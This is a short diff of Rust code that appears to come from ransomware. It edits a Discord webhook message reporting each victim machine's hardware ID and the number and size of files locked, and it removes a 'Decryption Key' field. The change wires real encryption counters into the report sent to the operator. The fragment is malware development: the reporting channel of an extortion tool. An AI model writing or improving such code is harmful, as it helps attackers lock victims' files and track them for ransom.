@@ -113,9 +113,8 @@ impl DiscordWebhook {
                 "color": 0x3D2022,
                 "fields": [
                     { "name": "Device Hardware ID", "value": &p.machine_hardware_id, "inline": false },
-                    { "name": "Decryption Key", "value": &p.machine_hardware_id, "inline": false },
-                    { "name": "Files Locked", "value": &p.machine_hardware_id, "inline": false },
-                    { "name": "Size Locked", "value": &p.machine_hardware_id, "inline": false }
+                    { "name": "Files Locked", "value": &p.counter.files_locked.clone(), "inline": false },
+                    { "name": "Size Locked", "value": &&p.counter.data_size.clone(), "inline": false }
                 ]
             }]
         });
